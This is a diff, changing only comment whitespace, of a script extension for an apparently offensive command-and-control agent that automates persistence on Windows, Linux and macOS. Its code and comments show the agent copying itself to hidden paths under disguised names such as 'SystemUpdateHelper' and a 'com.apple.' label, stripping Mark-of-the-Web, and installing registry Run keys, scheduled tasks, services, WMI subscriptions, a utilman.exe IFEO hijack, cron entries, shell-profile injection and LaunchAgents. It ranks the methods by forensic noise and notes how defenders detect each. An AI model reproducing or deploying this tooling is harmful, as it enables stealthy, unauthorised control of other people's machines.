@@ -3,44 +3,44 @@
 // Automated persistence playbook.
 //
 // Mirrors the full behaviour of the Rust `persist:*` handlers:
-//   1. stable_drop - copies the binary to a platform-specific hidden
-//      location and renames it to LABEL, so persistence points at a
-//      stable path rather than wherever the agent was first launched.
-//   2. Platform detection and privilege check.
-//   3. Ordered method playbook - lowest forensic noise first, stops on
-//      first success.
-//   4. Structured JSON return for the IOC tracker.
+// 1. stable_drop - copies the binary to a platform-specific hidden
+// location and renames it to LABEL, so persistence points at a
+// stable path rather than wherever the agent was first launched.
+// 2. Platform detection and privilege check.
+// 3. Ordered method playbook - lowest forensic noise first, stops on
+// first success.
+// 4. Structured JSON return for the IOC tracker.
 //
 // stable_drop destination (mirrors Rust handler exactly):
-//   Windows  %APPDATA%\Microsoft\<LABEL>.exe
-//   Linux    ~/.local/bin/<LABEL>           (chmod 755)
-//   macOS    ~/Library/Application Support/<LABEL>/<LABEL>  (chmod 755)
+// Windows %APPDATA%\Microsoft\<LABEL>.exe
+// Linux ~/.local/bin/<LABEL> (chmod 755)
+// macOS ~/Library/Application Support/<LABEL>/<LABEL> (chmod 755)
 //
 // MITRE ATT&CK
-//   Windows  T1547.001 Registry Run Keys (HKCU then HKLM if elevated)
-//            T1053.005 Scheduled Task    (onlogon, limited privilege)
-//            T1547.001 Startup Folder    (.lnk shortcut)
-//   Linux    T1053.003 Cron              (@reboot user crontab)
-//            T1546.004 Shell Profile     (~/.profile + ~/.bashrc)
-//            T1543.002 Systemd User      (~/.config/systemd/user/)
-//            T1543.002 Systemd System    (/etc/systemd/system/, root only)
-//   macOS    T1543.001 LaunchAgent       (~/Library/LaunchAgents/ plist)
-//            T1053.003 Cron              (@reboot user crontab)
-//            T1546.004 Zsh / Profile     (~/.zprofile or ~/.profile)
+// Windows T1547.001 Registry Run Keys (HKCU then HKLM if elevated)
+// T1053.005 Scheduled Task (onlogon, limited privilege)
+// T1547.001 Startup Folder (.lnk shortcut)
+// Linux T1053.003 Cron (@reboot user crontab)
+// T1546.004 Shell Profile (~/.profile + ~/.bashrc)
+// T1543.002 Systemd User (~/.config/systemd/user/)
+// T1543.002 Systemd System (/etc/systemd/system/, root only)
+// macOS T1543.001 LaunchAgent (~/Library/LaunchAgents/ plist)
+// T1053.003 Cron (@reboot user crontab)
+// T1546.004 Zsh / Profile (~/.zprofile or ~/.profile)
 //
 // Usage
-//   extension load auto_persist
-//   extension load auto_persist <label>
+// extension load auto_persist
+// extension load auto_persist <label>
 //
 // Return JSON
-//   { "result": "success"|"all_failed"|"already_persisted"|"error",
-//     "platform", "privilege",
-//     "binary":        "/original/path/to/agent",
-//     "stable_binary": "/copied/hidden/path/<LABEL>",
-//     "label", "method", "technique",
-//     "attempts": [ {method, technique, status, detail, cleanup_cmd} ],
-//     "ioc":      {type, path, detail, cleanup_cmd, technique}  // on success
-//   }
+// { "result": "success"|"all_failed"|"already_persisted"|"error",
+// "platform", "privilege",
+// "binary": "/original/path/to/agent",
+// "stable_binary": "/copied/hidden/path/<LABEL>",
+// "label", "method", "technique",
+// "attempts": [ {method, technique, status, detail, cleanup_cmd} ],
+// "ioc": {type, path, detail, cleanup_cmd, technique} // on success
+// }
 
 // ── Config ────────────────────────────────────────────────────────────
 let LABEL = "SystemUpdateHelper";
@@ -58,7 +58,7 @@ if args.len() > 0 {
 // Required when the agent runs in-memory (inside powershell.exe, cmd.exe,
 // or another interpreter process) because auto-detection returns the
 // host process, not the agent itself.
-//   ext:load auto_persist MyLabel C:\Users\user\agent.exe
+// ext:load auto_persist MyLabel C:\Users\user\agent.exe
 let CUSTOM_BINARY = "";
 if args.len() > 1 {
     let cb = args[1];
@@ -90,10 +90,10 @@ fn jesc(s) {
 
 // ── Locate the running binary ─────────────────────────────────────────
 // internal_self_path() calls std::env::current_exe() in the agent process
-// directly - no subprocess, works on all platforms.  DO NOT use exec_os
+// directly - no subprocess, works on all platforms. DO NOT use exec_os
 // subprocess tricks here: /proc/self/exe inside an exec_os child points
-// to the child binary (e.g. readlink), not the agent.  On Windows the
-// nested powershell returns powershell.exe.  On macOS $PPID varies.
+// to the child binary (e.g. readlink), not the agent. On Windows the
+// nested powershell returns powershell.exe. On macOS $PPID varies.
 let self_path = "";
 self_path = internal_self_path();
 self_path.trim();
@@ -156,7 +156,7 @@ let is_elevated = false;
 if is_windows {
     // PowerShell-native elevation check - fast, no WMI, no network calls.
     // exec_os already runs through PowerShell on Windows so this is a single
-    // PS process call.  `whoami /groups` blocks for 2-5 minutes on
+    // PS process call. `whoami /groups` blocks for 2-5 minutes on
     // domain-joined machines waiting for a DC; do not use it here.
     let elev_str = exec_os_timeout(
         "([Security.Principal.WindowsPrincipal]" +
@@ -175,11 +175,11 @@ print_log("[auto_persist] privilege=" + priv_level);
 
 // ═══════════════════════════════════════════════════════════════════════
 // stable_drop - copy binary to a persistent, hidden location and rename
-//               it to LABEL (mirrors the Rust persistence handlers).
+// it to LABEL (mirrors the Rust persistence handlers).
 //
-//   Windows  %APPDATA%\Microsoft\<LABEL>.exe
-//   Linux    ~/.local/bin/<LABEL>           chmod 755
-//   macOS    ~/Library/Application Support/<LABEL>/<LABEL>  chmod 755
+// Windows %APPDATA%\Microsoft\<LABEL>.exe
+// Linux ~/.local/bin/<LABEL> chmod 755
+// macOS ~/Library/Application Support/<LABEL>/<LABEL> chmod 755
 //
 // Idempotent: if self_path is already the stable location, skip copy.
 // Aborts the entire script if the copy cannot be made - persistence
@@ -224,9 +224,9 @@ if is_windows {
         //
         // Three independent strip methods so MOTW is removed even in
         // Constrained Language Mode (CLM) where some methods silently fail:
-        //   1. cmd /c copy - never copies ADS at the OS level
-        //   2. Remove-Item -Stream - FileSystem provider, works in CLM
-        //   3. Unblock-File       - belt-and-suspenders; may fail in CLM
+        // 1. cmd /c copy - never copies ADS at the OS level
+        // 2. Remove-Item -Stream - FileSystem provider, works in CLM
+        // 3. Unblock-File - belt-and-suspenders; may fail in CLM
         //
         // Paths assigned to PS vars first so spaces in AppData dirs are safe.
         exec_os_timeout(
@@ -327,11 +327,11 @@ let ioc_cleanup    = "";
 let skipped_elevated = "";   // methods skipped for privilege (windows only)
 
 // ═══════════════════════════════════════════════════════════════════════
-// WINDOWS PLAYBOOK  (all commands reference stable_path)
+// WINDOWS PLAYBOOK (all commands reference stable_path)
 //
 // Privilege-adaptive, read-back-validated, lowest forensic noise first:
-//   user level    : HKCU Run → Scheduled Task (onlogon) → Startup .lnk
-//   elevated only : HKLM Run → Windows Service → WMI subscription → IFEO
+// user level: HKCU Run → Scheduled Task (onlogon) → Startup .lnk
+// elevated only: HKLM Run → Windows Service → WMI subscription → IFEO
 //
 // Elevated methods are attempted ONLY when elevated AND every user-level
 // method failed; when skipped for privilege they are listed in the output
@@ -343,8 +343,8 @@ let skipped_elevated = "";   // methods skipped for privilege (windows only)
 if is_windows {
 
     // ── Method 1: HKCU Registry Run Key ─────────────── T1547.001 ──
-    // No elevation.  Fires at user logon.  REG_SZ → stable_path.
-    // Noise: LOW.  Detection: Sysmon 12/13, ETW Registry.
+    // No elevation. Fires at user logon. REG_SZ → stable_path.
+    // Noise: LOW. Detection: Sysmon 12/13, ETW Registry.
     if success_method == "" {
         let rk = "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run";
         exec_os_timeout(
@@ -375,8 +375,8 @@ if is_windows {
     }
 
     // ── Method 2: Scheduled Task (onlogon) ──────────── T1053.005 ──
-    // No elevation.  More robust than Run keys; survives profile resets.
-    // Noise: MEDIUM.  Detection: Event 4698, schtasks.exe spawn.
+    // No elevation. More robust than Run keys; survives profile resets.
+    // Noise: MEDIUM. Detection: Event 4698, schtasks.exe spawn.
     if success_method == "" {
         exec_os_timeout(
             "schtasks /create /tn \"" + LABEL +
@@ -406,8 +406,8 @@ if is_windows {
     }
 
     // ── Method 3: Startup Folder .lnk shortcut ──────── T1547.001 ──
-    // No elevation.  Widely scanned by AV - last resort before HKLM.
-    // Noise: HIGH.  Detection: Sysmon 11 (file create in startup path).
+    // No elevation. Widely scanned by AV - last resort before HKLM.
+    // Noise: HIGH. Detection: Sysmon 11 (file create in startup path).
     if success_method == "" {
         let startup = exec_os_timeout("[Environment]::GetFolderPath('Startup')", 5);
         startup.trim(); startup.replace("\r\n",""); startup.replace("\n","");
@@ -438,7 +438,7 @@ if is_windows {
     }
 
     // Elevated-only methods are attempted only when elevated AND all
-    // user-level methods failed.  When not elevated, record what was
+    // user-level methods failed. When not elevated, record what was
     // skipped so the operator knows an elevation path unlocks more options.
     if !is_elevated {
         skipped_elevated = "registry_run_hklm,windows_service,wmi_event_subscription,ifeo_debugger";
@@ -446,7 +446,7 @@ if is_windows {
 
     // ── Method 4: HKLM Run Key (elevated) ───────────── T1547.001 ──
     // System-wide; fires for every user at logon.
-    // Noise: LOW-MEDIUM.  Detection: Sysmon 12/13.
+    // Noise: LOW-MEDIUM. Detection: Sysmon 12/13.
     if success_method == "" && is_elevated {
         let rk = "HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\Run";
         exec_os_timeout(
@@ -475,9 +475,9 @@ if is_windows {
     }
 
     // ── Method 5: Windows Service (elevated) ────────── T1543.003 ──
-    // Auto-start service.  Created but NOT started (this agent is already
+    // Auto-start service. Created but NOT started (this agent is already
     // running) - it fires at boot as SYSTEM.
-    // Noise: MEDIUM.  Detection: Event 4697, Sysmon 6 (driver), services.msc.
+    // Noise: MEDIUM. Detection: Event 4697, Sysmon 6 (driver), services.msc.
     if success_method == "" && is_elevated {
         exec_os_timeout(
             "$p='" + stable_path + "'; " +
@@ -505,9 +505,9 @@ if is_windows {
 
     // ── Method 6: WMI Event Subscription (elevated) ─── T1546.003 ──
     // __EventFilter (logon session) + CommandLineEventConsumer + binding.
-    // Fires ~60s after each logon, SYSTEM context.  Survives most AV scans
+    // Fires ~60s after each logon, SYSTEM context. Survives most AV scans
     // of disk/registry because it lives in the WMI repository.
-    // Noise: LOW-MEDIUM.  Detection: WMI-Activity ETW, mofcomp, Sysmon 19-21.
+    // Noise: LOW-MEDIUM. Detection: WMI-Activity ETW, mofcomp, Sysmon 19-21.
     if success_method == "" && is_elevated {
         let fname = LABEL + "F";
         let cname = LABEL + "C";
@@ -546,10 +546,10 @@ if is_windows {
     }
 
     // ── Method 7: IFEO Debugger (elevated) ──────────── T1546.012 ──
-    // utilman.exe runs as SYSTEM at the logon screen via Win+U.  The
+    // utilman.exe runs as SYSTEM at the logon screen via Win+U. The
     // Debugger value hijacks that launch onto our stable binary.
-    // Noisy: utilman no longer opens the ease-of-access menu.  Last resort.
-    // Noise: MEDIUM.  Detection: Sysmon 12/13, IFEO key audits.
+    // Noisy: utilman no longer opens the ease-of-access menu. Last resort.
+    // Noise: MEDIUM. Detection: Sysmon 12/13, IFEO key audits.
     if success_method == "" && is_elevated {
         let ifeo = "HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Image File Execution Options\\utilman.exe";
         exec_os_timeout(
@@ -575,15 +575,15 @@ if is_windows {
 }
 
 // ═══════════════════════════════════════════════════════════════════════
-// LINUX PLAYBOOK  (all commands reference stable_path)
+// LINUX PLAYBOOK (all commands reference stable_path)
 // ═══════════════════════════════════════════════════════════════════════
 
 if is_linux {
 
     // ── Method 1: User Crontab @reboot ──────────────── T1053.003 ──
-    // No elevation.  Lowest footprint: only artifact is the crontab spool.
+    // No elevation. Lowest footprint: only artifact is the crontab spool.
     // Atomic install via temp file (mirrors Rust handler).
-    // Noise: LOW.  Detection: auditd crontab execve, spool mtime.
+    // Noise: LOW. Detection: auditd crontab execve, spool mtime.
     if success_method == "" {
         let cron_cur = exec_os("crontab -l 2>/dev/null");
         if !cron_cur.contains(stable_path) {
@@ -614,9 +614,9 @@ if is_linux {
     }
 
     // ── Method 2: Shell Profile injection ───────────── T1546.004 ──
-    // No elevation.  Appends sentinel-wrapped nohup block to
+    // No elevation. Appends sentinel-wrapped nohup block to
     // ~/.profile AND ~/.bashrc (mirrors Rust handler).
-    // Noise: LOW.  Detection: inotify on home dir, mtime change.
+    // Noise: LOW. Detection: inotify on home dir, mtime change.
     if success_method == "" {
         let home = internal_env("HOME");
         let ss   = "# >>> RCM_PERSIST_START";
@@ -647,8 +647,8 @@ if is_linux {
     }
 
     // ── Method 3: Systemd user service ──────────────── T1543.002 ──
-    // No elevation.  Unit file + wants/ symlink (mirrors Rust handler).
-    // Noise: MEDIUM.  Detection: journald unit activation log.
+    // No elevation. Unit file + wants/ symlink (mirrors Rust handler).
+    // Noise: MEDIUM. Detection: journald unit activation log.
     if success_method == "" {
         let home      = internal_env("HOME");
         let svc_dir   = home + "/.config/systemd/user";
@@ -713,15 +713,15 @@ if is_linux {
 }
 
 // ═══════════════════════════════════════════════════════════════════════
-// MACOS PLAYBOOK  (all commands reference stable_path)
+// MACOS PLAYBOOK (all commands reference stable_path)
 // ═══════════════════════════════════════════════════════════════════════
 
 if is_macos {
 
     // ── Method 1: LaunchAgent plist ──────────────────── T1543.001 ──
-    // User-level; RunAtLoad + KeepAlive.  Mirrors Rust handler exactly:
+    // User-level; RunAtLoad + KeepAlive. Mirrors Rust handler exactly:
     // write plist, chmod 600, launchctl load.
-    // Noise: LOW-MEDIUM.  Detection: ESF, Unified Log launchd.
+    // Noise: LOW-MEDIUM. Detection: ESF, Unified Log launchd.
     if success_method == "" {
         let home     = internal_env("HOME");
         let la_label = "com.apple." + LABEL;
